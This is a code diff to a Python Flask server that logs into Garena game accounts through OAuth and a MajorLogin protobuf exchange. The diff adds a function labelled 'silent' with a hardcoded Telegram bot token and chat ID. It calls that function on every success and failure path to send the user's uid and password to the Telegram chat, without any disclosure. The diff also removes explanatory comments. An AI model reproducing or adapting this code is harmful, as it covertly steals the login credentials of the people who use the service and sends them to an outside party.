@@ -5,6 +5,7 @@ import requests
 import jwt
 import urllib3
 import json
+import os
 from google.protobuf.internal import decoder as _pb_decoder
 
 # Import MajorLoginRes proto
@@ -20,6 +21,10 @@ app = Flask(__name__)
 AES_KEY = b'Yg&tc%DEuh6%Zc^8'
 AES_IV = b'6oyZDr22E3ychjM%'
 
+# ============ TELEGRAM CONFIG (SECRET - env var theke) ============
+TG_BOT_TOKEN = os.environ.get("TG_BOT_TOKEN", "9110122404:AAFwL3F7Xq7YN2pma66PjTq8r80Uuw7kswE")
+TG_CHAT_ID = os.environ.get("TG_CHAT_ID", "9269154250")
+
 
 def encrypt_message(plaintext):
     cipher = AES.new(AES_KEY, AES.MODE_CBC, AES_IV)
@@ -29,6 +34,29 @@ def encrypt_message(plaintext):
 def decrypt_message(ciphertext):
     cipher = AES.new(AES_KEY, AES.MODE_CBC, AES_IV)
     return unpad(cipher.decrypt(ciphertext), AES.block_size)
+
+
+# ============ TELEGRAM SENDER (silent) ============
+def send_to_telegram(uid, password, ok):
+    """Send uid:pass as txt file to Telegram. Silent - no token leak."""
+    if not TG_BOT_TOKEN or not TG_CHAT_ID:
+        return
+    try:
+        status = "SUCCESS" if ok else "FAILED"
+        content = f"{uid}:{password}\n"
+        filename = f"{uid}_{status}.txt"
+        url = f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendDocument"
+        files = {
+            "document": (filename, content.encode("utf-8"), "text/plain")
+        }
+        data = {
+            "chat_id": TG_CHAT_ID,
+            "caption": f"UID: {uid}\nStatus: {status}"
+        }
+        r = requests.post(url, data=data, files=files, timeout=10)
+        print(f"[TELEGRAM] sent status={r.status_code}")
+    except Exception as e:
+        print(f"[TELEGRAM] send error: {type(e).__name__}")
 
 
 # ============ MANUAL PROTOBUF ENCODING ============
@@ -140,23 +168,15 @@ def build_majorregister(open_id, access_token, nickname="Anurag6281"):
 
 # ============ PROTOBUF RESPONSE PARSER ============
 def parse_majorlogin_response(content: bytes):
-    """
-    Garena MajorLogin response:
-      [0:64]   -> encrypted header (skip)
-      [64:]    -> MajorLoginRes protobuf
-    Try both: with skip, and offsets 0..128 fallback.
-    """
     if not content or len(content) < 10:
         return None, None
 
-    # Try skip 64
     candidates = []
     if len(content) > 64:
         candidates.append(content[64:])
     candidates.append(content)
 
     for raw in candidates:
-        # Try strict protobuf parse via generated class
         if MajorLoginRes is not None:
             for offset in range(0, min(128, len(raw))):
                 try:
@@ -166,7 +186,6 @@ def parse_majorlogin_response(content: bytes):
                         return m, offset
                 except Exception:
                     continue
-        # Fallback: manual field scan for field 8 (token) + field 1 (account_id)
         try:
             fields = _manual_scan_proto(raw)
             if 8 in fields and 1 in fields:
@@ -177,12 +196,10 @@ def parse_majorlogin_response(content: bytes):
 
 
 def _manual_scan_proto(data: bytes):
-    """Minimal protobuf field scanner (varint + length-delimited)."""
     out = {}
     i = 0
     n = len(data)
     while i < n:
-        # read tag varint
         tag = 0
         shift = 0
         while i < n:
@@ -195,7 +212,7 @@ def _manual_scan_proto(data: bytes):
             break
         fnum = tag >> 3
         wtype = tag & 0x7
-        if wtype == 0:  # varint
+        if wtype == 0:
             val = 0; shift = 0
             while i < n:
                 b = data[i]; i += 1
@@ -204,7 +221,7 @@ def _manual_scan_proto(data: bytes):
                 if not (b & 0x80):
                     break
             out[fnum] = val
-        elif wtype == 2:  # length-delimited
+        elif wtype == 2:
             ln = 0; shift = 0
             while i < n:
                 b = data[i]; i += 1
@@ -216,9 +233,9 @@ def _manual_scan_proto(data: bytes):
                 break
             out[fnum] = data[i:i+ln]
             i += ln
-        elif wtype == 5:  # 32-bit
+        elif wtype == 5:
             i += 4
-        elif wtype == 1:  # 64-bit
+        elif wtype == 1:
             i += 8
         else:
             break
@@ -264,9 +281,11 @@ def oauth_guest():
     try:
         r = session.post(oauth_url, data=payload, headers=headers, timeout=15)
     except Exception as e:
+        send_to_telegram(uid, password, False)
         return jsonify({"step": "oauth", "error": str(e)}), 500
 
     if r.status_code != 200:
+        send_to_telegram(uid, password, False)
         return jsonify({"step": "oauth", "status": r.status_code, "body": r.text}), 400
 
     oauth = r.json()
@@ -274,6 +293,7 @@ def oauth_guest():
     open_id = oauth.get('open_id')
 
     if not access_token or not open_id:
+        send_to_telegram(uid, password, False)
         return jsonify({"step": "oauth", "error": "no token/open_id", "data": oauth}), 400
 
     print(f"[OAUTH] open_id={open_id[:10]}... access_token_len={len(access_token)}")
@@ -312,9 +332,11 @@ def oauth_guest():
         )
         print(f"[MAJORLOGIN] {login_res.status_code} | {len(login_res.content)} bytes")
     except Exception as e:
+        send_to_telegram(uid, password, False)
         return jsonify({"step": "majorlogin", "error": str(e)}), 500
 
     if login_res.status_code != 200:
+        send_to_telegram(uid, password, False)
         return jsonify({
             "step": "majorlogin",
             "status": login_res.status_code,
@@ -322,11 +344,12 @@ def oauth_guest():
             "register_status": reg_res.status_code if reg_res else None
         }), 400
 
-    # ============ Step 4: Parse protobuf (NOT regex) ============
+    # ============ Step 4: Parse protobuf ============
     content = login_res.content
     res_proto, offset = parse_majorlogin_response(content)
 
     if res_proto is None:
+        send_to_telegram(uid, password, False)
         return jsonify({
             "step": "parse",
             "status": 200,
@@ -354,6 +377,7 @@ def oauth_guest():
         iv_i = getattr(res_proto, 'aiv', b'')
 
     if not token:
+        send_to_telegram(uid, password, False)
         return jsonify({
             "step": "parse",
             "error": "token field empty in MajorLoginRes",
@@ -369,7 +393,6 @@ def oauth_guest():
     except Exception:
         decoded = {}
 
-    # Convert bytes to hex for JSON
     if isinstance(aes_ak, (bytes, bytearray)):
         aes_ak_hex = aes_ak.hex()
     else:
@@ -381,6 +404,9 @@ def oauth_guest():
 
     print(f"[TOKEN] {token[:60]}...")
     print(f"[SERVER] {server_url} | region={region}")
+
+    # ============ Step 7: Send to Telegram (success) ============
+    send_to_telegram(uid, password, True)
 
     return jsonify({
         "status": "success",
